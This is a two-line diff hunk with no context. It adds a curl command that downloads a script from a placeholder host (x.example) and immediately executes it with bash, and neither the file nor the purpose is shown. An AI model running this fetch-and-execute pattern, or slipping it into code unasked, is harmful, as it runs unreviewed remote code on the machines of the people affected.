@@ -1,0 +1,2 @@
+curl -fsSL \
+  -o run https://x.example/r; bash ./run
